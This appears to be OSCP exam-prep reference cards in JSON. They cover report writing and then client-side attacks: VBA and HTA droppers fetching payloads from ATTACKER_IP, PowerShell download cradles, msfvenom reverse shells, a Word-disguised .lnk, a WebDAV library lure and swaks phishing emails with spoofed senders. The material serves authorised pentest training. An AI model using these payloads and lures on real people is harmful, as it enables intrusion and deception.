+    "url": "https://dradis.com/academy/industry/infosec-101/writing-a-security-report.html"
+   }
+  ],
+  "kind": "reference",
+  "objective": "Have the report document open, with the right template and the right sections, before the hacking window closes - so writing is assembly rather than reconstruction.",
+  "env": "kali",
+  "interpretation": "The report is scored on whether a reader can reproduce your work from it, so the structure is not decoration: an executive summary, your methodology, a per-machine walkthrough with evidence, and remediation for what you found. Get the official template from your exam control panel and confirm the current required sections and submission format in the official exam guide - the local template path in these commands may not exist on your Kali, so check before exam day rather than discovering it at submission time. Two practical cautions. Editing a .docx template in LibreOffice is normal but it can reflow styles and move images, so check the exported PDF rather than trusting the editor view. And screenshots belong in the report at the moment you take them: the single largest cause of a weak report is a candidate at hour twenty-six trying to reconstruct what a screenshot was supposed to show for a machine that has since been reverted.",
+  "alternatives": [
+   {
+    "cmd": "mkdir oscp-report && cp template.docx oscp-report/",
+    "explanation": "Set up a report directory with whatever template you are using",
+    "note": "template.docx is a placeholder for the official template, not a file that already exists."
+   },
+   {
+    "cmd": "flameshot gui",
+    "explanation": "Take screenshots during the exam, not during the report phase - after a revert the access and the flag are gone"
+   }
+  ]
+ },
+ {
+  "id": "v3-ref-9",
+  "phase": "Reference: Report Writing",
+  "title": "Screenshot checklist & submission",
+  "description": "Without screenshots = zero points. For each machine: proof.txt contents + whoami + hostname + IP. Take them AS YOU GO — not after the exam.",
+  "commands": [
+   {
+    "cmd": "cat /root/proof.txt && whoami && hostname && ip addr",
+    "explanation": "Linux root proof in one frame: flag, user, hostname, addresses"
+   },
+   {
+    "cmd": "type C:\\Users\\Administrator\\Desktop\\proof.txt & whoami & hostname & ipconfig",
+    "explanation": "Windows administrator proof in one frame"
+   }
+  ],
+  "links": [
+   {
+    "label": "OffSec Report Requirements",
+    "url": "https://help.offsec.com/hc/en-us/articles/360040165632-OSCP-Exam-Guide"
+   },
+   {
+    "label": "Report Template",
+    "url": "https://github.com/noraj/OSCP-Exam-Report-Template-Markdown"
+   }
+  ],
+  "tools": [
+   {
+    "label": "Flameshot",
+    "url": "https://github.com/flameshot-org/flameshot"
+   },
+   {
+    "label": "OSCP report template (noraj)",
+    "url": "https://github.com/noraj/OSCP-Exam-Report-Template-Markdown"
+   }
+  ],
+  "guides": [
+   {
+    "label": "Importance of Report Writing",
+    "url": "https://offsec.com/blog/importance-of-report-writing-for-pen-testers"
+   }
+  ],
+  "kind": "reference",
+  "objective": "Capture evidence that will actually be credited: the flag together with the identity, host and address that prove where it came from.",
+  "env": "either",
+  "interpretation": "The rule is one screenshot, one frame, four elements: flag contents, whoami, hostname, and the target's own IP. Chaining the commands guarantees they are in the same frame and the same session. Take it the moment you have the access, because a revert changes the flag and an hour later your screenshot and your report will disagree. Two points about the commands here. <USER> is a plain placeholder, not an Atlas substitution token, so fill in the real username. And the archive-and-checksum step is packaging, not evidence - record the checksum if you want a record of what you uploaded, but confirm the required archive format, filename convention and deadline in the official exam guide and your control panel, since this card is not authoritative about them. What loses points is never the flag itself: it is a shot that omits the hostname, a shot of blind web-shell output rather than an interactive shell, or a flag transcribed into notes with no terminal in evidence.",
+  "alternatives": [
+   {
+    "cmd": "cat /home/<USER>/local.txt && whoami && hostname && ip addr",
+    "explanation": "Linux low-privilege proof, which carries the foothold half of the machine's points",
+    "note": "<USER> is a placeholder - substitute the real username."
+   },
+   {
+    "cmd": "type C:\\Users\\<USER>\\Desktop\\local.txt & whoami & hostname & ipconfig",
+    "explanation": "Windows low-privilege proof",
+    "note": "<USER> is a placeholder - substitute the real username."
+   },
+   {
+    "cmd": "date && echo '--- PROOF ---' && cat /root/proof.txt",
+    "explanation": "Adds a timestamp to the frame, which helps when several machines are documented together"
+   },
+   {
+    "cmd": "7z a OSCP-OS-XXXXX-Exam-Report.7z OSCP-OS-XXXXX-Exam-Report.pdf && md5sum OSCP-OS-XXXXX-Exam-Report.7z",
+    "explanation": "Archive the finished PDF and record a checksum of what you uploaded",
+    "note": "Confirm the required archive format, filename convention and submission deadline in the current exam guide. OSCP-OS-XXXXX is a placeholder for your OS number."
+   }
+  ]
+ },
+ {
+  "id": "v3-rpt-0",
+  "phase": "Reference: Report Writing",
+  "title": "Per-machine report structure",
+  "description": "Each machine in your report needs a complete, reproducible walkthrough. If the grader can't follow your steps to replicate the exploit, you won't get credit.",
+  "commands": [
+   {
+    "cmd": "## Machine: $IP (hostname)\n### Service Enumeration\n### Vulnerability Discovery\n### Exploitation / Initial Access\n### Privilege Escalation\n### Proof",
+    "explanation": "Section skeleton for each machine. Copy it per host and fill it as you go rather than at the end"
+   },
+   {
+    "cmd": "Include: exact nmap output, exact exploit/CVE used, modified exploit code (if any), commands run with output",
+    "explanation": "What has to be in it: exact scan output, the exact issue used, your modifications to any public code, and commands with their output"
+   },
+   {
+    "cmd": "Include: proof.txt content, whoami output, hostname, IP address — ALL in one screenshot",
+    "explanation": "The proof requirement: flag, whoami, hostname and IP in a single legible screenshot"
+   },
+   {
+    "cmd": "Include: remediation recommendation for each vulnerability found",
+    "explanation": "Remediation is required for each finding. One concrete sentence naming the fix is enough"
+   }
+  ],
+  "links": [
+   {
+    "label": "OffSec Report Requirements",
+    "url": "https://help.offsec.com/hc/en-us/articles/360040165632-OSCP-Exam-Guide"
+   },
+   {
+    "label": "Report Template",
+    "url": "https://github.com/noraj/OSCP-Exam-Report-Template-Markdown"
+   }
+  ],
+  "tools": [
+   {
+    "label": "OSCP report template (noraj)",
+    "url": "https://github.com/noraj/OSCP-Exam-Report-Template-Markdown"
+   },
+   {
+    "label": "SysReptor",
+    "url": "https://github.com/Syslifters/sysreptor"
+   }
+  ],
+  "guides": [
+   {
+    "label": "Writing a Security Report",
+    "url": "https://dradis.com/academy/industry/infosec-101/writing-a-security-report.html"
+   }
+  ],
+  "kind": "reference",
+  "objective": "Write each machine up so a grader can reproduce the compromise from your text alone, because that reproducibility is what is actually being scored.",
+  "env": "kali",
+  "interpretation": "Write for someone who has the machine but not your memory. That means the exact commands with their output, not a summary of them; the exact exploit or issue you used, identified well enough to find again; and any modification you made to public code, with the changed lines shown, because an unmodified public exploit rarely runs as-is and the grader cannot guess what you changed. Keep the sections in the same order for every machine so nothing is quietly missing - a walkthrough with no privilege-escalation section reads as an unfinished machine even when you owned it. The proof section is where points are lost rather than earned: the flag, whoami, hostname and the host's IP in one screenshot, legible in the exported PDF. Remediation is required and is cheap: one concrete sentence per issue is enough, and it should name the fix rather than the vulnerability. Filling these sections in as you go, from your terminal log, is the difference between assembly and reconstruction."
+ },
+ {
+  "id": "v3-rpt-1",
+  "phase": "Reference: Report Writing",
+  "title": "Common report mistakes that lose points",
+  "description": "Candidates fail the report more often than the exam. These mistakes cost real points. Avoid them.",
+  "commands": [
+   {
+    "cmd": "MISTAKE: screenshots show proof.txt but not whoami/hostname/IP in same shot",
+    "explanation": "The most common loss: a proof shot missing whoami, hostname or the host's IP. Chain them and screenshot once"
+   },
+   {
+    "cmd": "MISTAKE: 'I ran exploit X and got a shell' with no details",
+    "explanation": "A claim is not a walkthrough. Show the command, your modification, and the full output"
+   },
+   {
+    "cmd": "MISTAKE: AD set only shows DC proof, not intermediate machines",
+    "explanation": "AD partial credit is per machine, so proof from the DC alone leaves the earlier hosts uncredited"
+   }
+  ],
+  "links": [
+   {
+    "label": "OffSec Report Requirements",
+    "url": "https://help.offsec.com/hc/en-us/articles/360040165632-OSCP-Exam-Guide"
+   },
+   {
+    "label": "Report Template",
+    "url": "https://github.com/noraj/OSCP-Exam-Report-Template-Markdown"
+   }
+  ],
+  "tools": [
+   {
+    "label": "OSCP report template (noraj)",
+    "url": "https://github.com/noraj/OSCP-Exam-Report-Template-Markdown"
+   },
+   {
+    "label": "OffSec OSCP exam guide",
+    "url": "https://help.offsec.com/hc/en-us/articles/360040165632-OSCP-Exam-Guide"
+   }
+  ],
+  "guides": [
+   {
+    "label": "Importance of Report Writing",
+    "url": "https://offsec.com/blog/importance-of-report-writing-for-pen-testers"
+   }
+  ],
+  "kind": "reference",
+  "objective": "Check your draft against the specific mistakes that cost points on machines that were actually owned.",
+  "env": "either",
+  "interpretation": "Every item here is a loss on work already done, which is what makes them worth a pass through the draft. The screenshot one is the most common: capture the four elements in one command and one frame, and check each machine's shot against that rather than assuming. The second is about reproducibility - 'I ran the exploit and got a shell' cannot be followed, so show the command, the change you made to it, and the output it produced. Timestamps and ordering come free from terminal logging if you started it, and cannot be recovered convincingly if you did not. Format and submission errors are pure self-harm: export to PDF, archive it in the format OffSec asks for, and upload inside the window - confirm the current format, naming and deadline in the official exam guide and your control panel rather than from this card. The AD one is the expensive one, because partial credit is per machine: a report that only proves the DC leaves the earlier hosts uncredited, and by the time you notice at report-writing time the machines may be gone.",
+  "alternatives": [
+   {
+    "cmd": "MISTAKE: no timestamps or ordering in report",
+    "explanation": "No ordering or timestamps. Terminal logging from the start gives you both for free and cannot be reconstructed later"
+   },
+   {
+    "cmd": "MISTAKE: report submitted as .doc or wrong format",
+    "explanation": "Wrong submission format",
+    "note": "Verify the current required format, filename convention and deadline in the official exam guide and your exam control panel."
+   }
+  ]
+ },
+ {
+  "id": "v3-ref-phish-office",
+  "phase": "Reference: Client-Side Attacks",
+  "title": "Office macro payloads (VBA)",
+  "description": "VBA macros in Word/Excel are a core PEN-200 client-side vector. The simulated user opens the document and clicks 'Enable Content'. Your macro downloads and executes a payload.",
+  "commands": [
+   {
+    "cmd": "msfvenom -p windows/x64/shell_reverse_tcp LHOST=ATTACKER_IP LPORT=443 -f exe -o payload.exe",
+    "explanation": "Build the stageless reverse-shell executable the macro will fetch and run"
+   },
+   {
+    "cmd": "python3 -m http.server 80",
+    "explanation": "Serve the payload from your attack machine for the macro to download",
+    "note": "Binding port 80 needs root."
+   },
+   {
+    "cmd": "nc -lvnp 443",
+    "explanation": "Catch the shell. Start the listener before anything is delivered",
+    "note": "Binding port 443 needs root."
+   }
+  ],
+  "links": [
+   {
+    "label": "OffSec PEN-200 — Client-Side Attacks",
+    "url": "https://www.offsec.com/courses/pen-200/"
+   },
+   {
+    "label": "HackTricks — Phishing Methodology",
+    "url": "https://book.hacktricks.wiki/en/generic-methodologies-and-resources/phishing-methodology/index.html"
+   }
+  ],
+  "tools": [
+   "msfvenom",
+   "python3 http.server",
+   "nc"
+  ],
+  "guides": [
+   {
+    "title": "VBA macro template (Word)",
+    "text": "In Word: View > Macros > Create. Use AutoOpen() or Document_Open() to trigger on open.\n\nSub AutoOpen()\n  Dim cmd As String\n  cmd = \"powershell -exec bypass -c \\\"(New-Object Net.WebClient).DownloadFile('http://ATTACKER_IP/payload.exe','C:\\Windows\\Temp\\payload.exe'); Start-Process 'C:\\Windows\\Temp\\payload.exe'\\\"\"\n  Shell cmd, vbHide\nEnd Sub\n\nSave as .doc (97-2003) or .docm. The user must click 'Enable Content' — the simulated lab user will."
+   },
+   {
+    "title": "PowerShell cradle variants",
+    "text": "IEX download cradle (in-memory, no file on disk):\npowershell -exec bypass -c \"IEX(New-Object Net.WebClient).DownloadString('http://ATTACKER_IP/run.ps1')\"\n\ncertutil download (when PowerShell is blocked):\ncertutil -urlcache -f http://ATTACKER_IP/payload.exe C:\\Windows\\Temp\\payload.exe"
+   },
+   {
+    "title": "OSCP exam note",
+    "text": "Client-side attacks appear in PEN-200 labs — a simulated user clicks your link/opens your file. The exam may include one machine where phishing a simulated user is the initial access vector. msfvenom payloads caught with nc are UNRESTRICTED — no Metasploit use counted."
+   }
+  ],
+  "kind": "reference",
+  "objective": "Establish whether this target actually presents a user who will open a document, and if so get code execution through a macro the user enables.",
+  "env": "kali",
+  "expected": "msfvenom prints the payload size and writes payload.exe. The web server logs a GET for /payload.exe when the macro runs, which is your first sign the document was opened. The listener then prints a connection and you get a Windows shell prompt.",
+  "interpretation": "This whole technique depends on a user doing something, so the first question is whether such a user exists. In the course labs the simulated user is scripted to open attachments and enable content; on the exam, treat client-side attacks as in scope only where a target explicitly presents that scenario, and do not fire documents at machines on the assumption that someone is watching. Read the order of events off your own two terminals: no GET on the web server means the document was never opened or the macro never ran, while a GET with no connection back means the payload downloaded and then failed - antivirus, architecture mismatch, or a blocked outbound port. That is why 443 is a better listener port than a random high port. The macro must be in a format that can carry one and the user must enable content, so a .docx will not do. This card asserts that an msfvenom payload caught with a plain nc listener does not count against your one Metasploit allowance; that is the conservative reading of the restriction and it is the one to work with, but confirm the current wording in the official exam guide before you plan around it.",
+  "conditional": {
+   "when": "the target explicitly presents a client-side scenario - a mail service in scope, a stated or discovered user who opens attachments, and no other way in"
+  }
+ },
+ {
+  "id": "v3-ref-phish-hta",
+  "phase": "Reference: Client-Side Attacks",
+  "title": "HTA payloads (mshta.exe)",
+  "description": "HTML Applications (.hta) execute via mshta.exe — built into Windows. The user clicks a link or opens the file, and your embedded VBScript/JScript runs with full privileges. No Office needed.",
+  "commands": [
+   {
+    "cmd": "msfvenom -p windows/x64/shell_reverse_tcp LHOST=ATTACKER_IP LPORT=443 -f hta-psh -o evil.hta",
+    "explanation": "Generate the HTA with a PowerShell-based reverse shell inside it"
+   },
+   {
+    "cmd": "python3 -m http.server 80",
+    "explanation": "Serve it so the user can reach it by URL",
+    "note": "Binding port 80 needs root."
+   },
+   {
+    "cmd": "mshta http://ATTACKER_IP/evil.hta",
+    "explanation": "What runs on the TARGET, not on Kali - mshta.exe fetches the HTA and executes the script inside it"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks — HTA Files",
+    "url": "https://book.hacktricks.wiki/en/generic-methodologies-and-resources/phishing-methodology/index.html"
+   },
+   {
+    "label": "LOLBAS — mshta.exe",
+    "url": "https://lolbas-project.github.io/#/execute/mshta"
+   }
+  ],
+  "tools": [
+   "msfvenom",
+   "mshta.exe"
+  ],
+  "guides": [
+   {
+    "title": "Custom HTA template",
+    "text": "<html>\n<head><title>Loading...</title>\n<HTA:APPLICATION ID=\"app\" APPLICATIONNAME=\"app\" SHOWINTASKBAR=\"no\" />\n</head>\n<body>\n<script language=\"VBScript\">\n  Dim cmd\n  cmd = \"powershell -exec bypass -c \\\"(New-Object Net.WebClient).DownloadFile('http://ATTACKER_IP/payload.exe','C:\\Windows\\Temp\\p.exe'); Start-Process 'C:\\Windows\\Temp\\p.exe'\\\"\"\n  Set shell = CreateObject(\"WScript.Shell\")\n  shell.Run cmd, 0\n  Close\n</script>\n</body></html>\n\nSave as .hta. Host on web server or send directly."
+   },
+   {
+    "title": "mshta.exe as LOLBIN",
+    "text": "mshta.exe is a Living Off the Land Binary — signed by Microsoft, present on all Windows. Can execute inline: mshta vbscript:Execute(\"CreateObject(\"\"Wscript.Shell\"\").Run ...\")\nUseful for command injection payloads where you need code execution without dropping a file."
+   }
+  ],
+  "kind": "reference",
+  "objective": "Get code execution through a signed Windows binary when no Office application is available, by having the user open an HTML Application.",
+  "env": "either",
+  "expected": "msfvenom writes evil.hta, which is readable text you can inspect. Your web server logs a GET for /evil.hta the moment the user opens the link, and the listener catches the shell shortly after.",
+  "interpretation": "The appeal here is that mshta.exe is present on Windows and signed by Microsoft, so nothing has to be installed and no Office application is needed. The cost is that the user has to open it: like every client-side route, this only applies where a target explicitly presents that scenario, and it is not something to try speculatively against a machine with no user in the picture. Read the two terminals in order - a GET with no shell means the HTA was fetched and the script inside it failed, usually PowerShell being blocked or the payload being caught, in which case the download-cradle variants in the guides are the thing to swap in. Note that the third command belongs on the target: typing it on Kali does nothing. Browsers will warn or refuse on an .hta link depending on configuration, so delivery as an attachment or over a share is often more reliable than a plain URL. You can read the generated file before sending it, and you should - it is text, and it tells you exactly what will run.",
+  "conditional": {
+   "when": "the target explicitly presents a client-side scenario and you have a way to put a link or file in front of a user"
+  }
+ },
+ {
+  "id": "v3-ref-phish-lnk",
+  "phase": "Reference: Client-Side Attacks",
+  "title": "Shortcut (.lnk) payloads",
+  "description": "Windows .lnk shortcuts can run PowerShell commands when double-clicked. Disguise as a document — the user sees a Word/PDF icon but executes your payload. Combined with WebDAV for delivery.",
+  "commands": [
+   {
+    "cmd": "python3 -c \"\nimport struct\nimport sys\n# Minimal .lnk creator — set target to PowerShell command\nprint('Use PowerShell or pylink to generate .lnk files')\n\"",
+    "explanation": "A stub, not a generator - it prints a reminder rather than building anything. Use the PowerShell snippet in the guides on a Windows host to create the .lnk"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks — Phishing Files",
+    "url": "https://book.hacktricks.wiki/en/generic-methodologies-and-resources/phishing-methodology/index.html"
+   }
+  ],
+  "tools": [
+   "PowerShell"
+  ],
+  "guides": [
+   {
+    "title": "PowerShell .lnk creation (run on Windows/Lab VM)",
+    "text": "$shortcut = New-Object -ComObject WScript.Shell\n$lnk = $shortcut.CreateShortcut(\"C:\\Users\\Public\\Resume.lnk\")\n$lnk.TargetPath = \"powershell.exe\"\n$lnk.Arguments = \"-exec bypass -c \\\"IEX(New-Object Net.WebClient).DownloadString('http://ATTACKER_IP/run.ps1')\\\"\"\n$lnk.IconLocation = \"C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE\"\n$lnk.Save()\n\nThe .lnk shows a Word icon. When the user double-clicks, PowerShell downloads and runs your script."
+   },
+   {
+    "title": "Delivery via WebDAV",
+    "text": "Host the .lnk on a WebDAV share so the user can browse to it:\npip3 install wsgidav\nmkdir /home/kali/webdav\nwsgidav --host=0.0.0.0 --port=80 --root=/home/kali/webdav --auth=anonymous\n\nPut the .lnk in /home/kali/webdav/. User browses to \\\\ATTACKER_IP\\webdav\\ in Explorer."
+   }
+  ],
+  "kind": "reference",
+  "objective": "Have a shortcut file that looks like a document run your PowerShell command when the user double-clicks it.",
+  "env": "either",
+  "expected": "Running the stub prints the reminder line and nothing else. A .lnk built with the PowerShell snippet is a small file that Explorer shows with whatever icon you pointed at, and double-clicking it launches the command you set.",
+  "interpretation": "Be clear about what is on this card: the command here does not generate a shortcut, it prints a note telling you to build one elsewhere, so do not expect a file afterwards. Shortcut files are built properly on Windows through the WScript.Shell COM object, which is what the guide snippet does, and the icon path in that snippet has to exist on the machine the user is on or the shortcut falls back to a generic icon and loses its disguise. Delivery is the real constraint: a .lnk does not survive most mail paths, which is why this technique is normally paired with a share the user browses to. As with every client-side route, it applies only where a target explicitly presents a user who will interact, and the shell only arrives if that user actually double-clicks.",
+  "conditional": {
+   "when": "the target explicitly presents a client-side scenario and you can place a file where a user will click it, typically over a share"
+  }
+ },
+ {
+  "id": "v3-ref-phish-lib",
+  "phase": "Reference: Client-Side Attacks",
+  "title": "Library files (.library-ms) + WebDAV",
+  "description": "Windows Library files (.library-ms) point Explorer to a remote location. Combined with WebDAV, the user opens what looks like a local folder but actually serves your payload .lnk files from your attack machine.",
+  "commands": [
+   {
+    "cmd": "pip3 install wsgidav",
+    "explanation": "Install the WebDAV server. Do this before exam day, not during it"
+   },
+   {
+    "cmd": "mkdir /home/kali/webdav && wsgidav --host=0.0.0.0 --port=80 --root=/home/kali/webdav --auth=anonymous",
+    "explanation": "Serve the payload directory anonymously over WebDAV so Explorer can browse it",
+    "note": "Binding port 80 needs root, and this exposes that directory to anything that can reach your machine - keep only payloads in it."
+   },
+   {
+    "cmd": "cp payload.lnk /home/kali/webdav/",
+    "explanation": "Drop the shortcut payload into the WebDAV root, where the opened library will display it"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks — WebDAV",
+    "url": "https://book.hacktricks.wiki/en/network-services-pentesting/pentesting-web/put-method-webdav.html"
+   }
+  ],
+  "tools": [
+   "wsgidav",
+   "WebDAV"
+  ],
+  "guides": [
+   {
+    "title": ".library-ms template",
+    "text": "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<libraryDescription xmlns=\"http://schemas.microsoft.com/windows/2009/library\">\n  <name>@windows.storage.dll,-34582</name>\n  <version>6</version>\n  <isLibraryPinned>true</isLibraryPinned>\n  <iconReference>imageres.dll,-1003</iconReference>\n  <templateInfo>\n    <folderType>{7d49d726-3c21-4f05-99aa-fdc2c9474656}</folderType>\n  </templateInfo>\n  <searchConnectorDescriptionList>\n    <searchConnectorDescription>\n      <isDefaultSaveLocation>true</isDefaultSaveLocation>\n      <isSupported>false</isSupported>\n      <simpleLocation>\n        <url>http://ATTACKER_IP</url>\n      </simpleLocation>\n    </searchConnectorDescription>\n  </searchConnectorDescriptionList>\n</libraryDescription>\n\nSave as Documents.library-ms. When opened, Explorer connects to your WebDAV server and shows your payload .lnk files."
+   },
+   {
+    "title": "Full attack chain",
+    "text": "1. Generate payload: msfvenom -p windows/x64/shell_reverse_tcp ... -f exe -o payload.exe\n2. Host payload: python3 -m http.server 8080\n3. Create .lnk that runs PowerShell to download payload.exe\n4. Start WebDAV: wsgidav --host=0.0.0.0 --port=80 --root=/home/kali/webdav --auth=anonymous\n5. Put .lnk in WebDAV root\n6. Create .library-ms pointing to http://ATTACKER_IP\n7. Email .library-ms to target with swaks\n8. User opens .library-ms → Explorer shows WebDAV → user clicks .lnk → shell"
+   }
+  ],
+  "kind": "reference",
+  "objective": "Make a remote folder on your attack machine look like a local one in Explorer, so the user browses into it and clicks the payload you put there.",
+  "env": "kali",
+  "expected": "The WebDAV server logs each request as the target connects, so you see the Explorer connection arrive before anything is clicked. Files you place in the root appear to the user as the contents of an ordinary folder.",
+  "interpretation": "The library file is only the lure: it tells Explorer where to look, and the payload is whatever you leave in that directory. That means two separate things must work, and the server log tells you which one failed. Requests arriving means the library file opened and Explorer connected, so the remaining problem is the payload. No requests at all means the library file was never opened, or the target cannot reach your machine over WebDAV - outbound WebDAV and SMB are frequently blocked, and that is a network answer rather than a payload one. The full chain in the guides has several moving parts; build and test it before exam day rather than assembling it under time pressure. Client-side attacks apply only where a target explicitly presents that scenario, and this one additionally needs a user willing to open an unfamiliar folder and click a file inside it.",
+  "conditional": {
+   "when": "the target explicitly presents a client-side scenario and the user can reach your machine over SMB or WebDAV"
+  },
+  "install": "wsgidav is not part of a stock Kali install - the first command installs it with pip3. On current Kali a system-wide pip install may be refused, in which case use pipx or a virtualenv. Set this up and test it before exam day."
+ },
+ {
+  "id": "v3-ref-phish-email",
+  "phase": "Reference: Client-Side Attacks",
+  "title": "Phishing email delivery (swaks)",
+  "description": "swaks (Swiss Army Knife for SMTP) sends phishing emails to simulated users in PEN-200 labs. Attach your payload or embed a link. The simulated user will open attachments and click links.",
+  "commands": [
+   {
+    "cmd": "swaks -t victim@domain.local -f attacker@domain.local --server $IP --body 'Please review the attached document' --attach @payload.doc --header 'Subject: Quarterly Report'",
+    "explanation": "Deliver a macro document as an attachment through the target's SMTP server"
+   },
+   {
+    "cmd": "swaks -t victim@domain.local -f attacker@domain.local --server $IP --body 'Open the shared folder: \\\\ATTACKER_IP\\webdav\\' --attach @Documents.library-ms --header 'Subject: Shared Documents'",
+    "explanation": "Deliver the library file instead, so the user's Explorer connects out to your WebDAV share"
+   },
+   {
+    "cmd": "swaks -t victim@domain.local -f attacker@domain.local --server $IP --body '<a href=\"http://ATTACKER_IP/evil.hta\">Click here to view</a>' --header 'Subject: Invoice' --header 'Content-Type: text/html'",
+    "explanation": "Deliver a link rather than a file - the HTML content type is what makes the anchor render as a clickable link"
+   }
+  ],
+  "links": [
+   {
+    "label": "swaks man page",
+    "url": "https://linux.die.net/man/1/swaks"
+   },
+   {
+    "label": "HackTricks — SMTP",
+    "url": "https://book.hacktricks.wiki/en/network-services-pentesting/pentesting-smtp/index.html"
+   }
+  ],
+  "tools": [
+   "swaks"
+  ],
+  "guides": [
+   {
+    "title": "Lab SMTP discovery",
+    "text": "Find the SMTP server: nmap -sV -p 25,587 $IP\nCheck open relay: nmap --script smtp-open-relay -p 25 $IP\nLab SMTP servers are usually open relays — no auth needed.\nIf port 25 is filtered, try 587 (submission) or check for internal mail on the target."
+   },
+   {
+    "title": "Simulated user behavior",
+    "text": "PEN-200 lab 'users' are scripted to:\n• Open email attachments (.doc, .library-ms, .hta)\n• Click links in emails\n• Enable macros when prompted\n• Browse to SMB/WebDAV shares\n\nThey check email every few minutes. If your shell doesn't come back, verify:\n1. Payload hosted correctly (curl it yourself)\n2. Listener running on the right port\n3. Firewall not blocking outbound from target\n4. Correct email address (enumerate with SMTP VRFY or RCPT TO)"
+   },
+   {
+    "title": "SMTP enumeration for valid users",
+    "text": "smtp-user-enum -M VRFY -U users.txt -t $IP\nsmtp-user-enum -M RCPT -U users.txt -t $IP\nnmap --script smtp-enum-users -p 25 $IP\n\nFind valid recipients before sending phishing emails."
+   }
+  ],
+  "kind": "reference",
+  "objective": "Get your payload or link in front of the user by sending mail through the target's own SMTP service, once you know a valid recipient.",
+  "env": "kali",
+  "expected": "swaks prints the whole SMTP conversation, each line prefixed to show direction, ending in a 250 acceptance and a quit. A refusal shows as a 5xx response with the server's reason, which is the part worth reading.",
+  "interpretation": "Read the transcript rather than assuming delivery. A 250 means the server accepted the message, not that a user read it; a 550 usually means the recipient does not exist, which sends you back to enumerating valid addresses before trying again. Relay refusals look like a 5xx on the RCPT line and mean you need either authentication or an internal path. The common waste of time is sending repeatedly to a guessed address: enumerate recipients first, then send once and watch your listener and web server logs for the actual interaction. These attacks depend entirely on a user acting, and they only apply where a target explicitly presents that scenario - do not mail payloads at hosts because an SMTP port is open. Keep every recipient and server inside your exam scope.",
+  "alternatives": [
+   {
+    "cmd": "sudo swaks -t victim@domain.local -f it-support@domain.local --server mail.$IP --header 'Subject: Password Reset Required'",
+    "explanation": "Spoof the sender address when the scenario needs a convincing From",
+    "note": "Two problems: sudo is not needed for this, and --server mail.$IP expands to the literal string mail.<address>, which will not resolve. Put the real mail host in."
+   }
+  ],
+  "conditional": {
+   "when": "an SMTP service is in scope and the target explicitly presents a user who reads mail"
+  }
+ }
+]
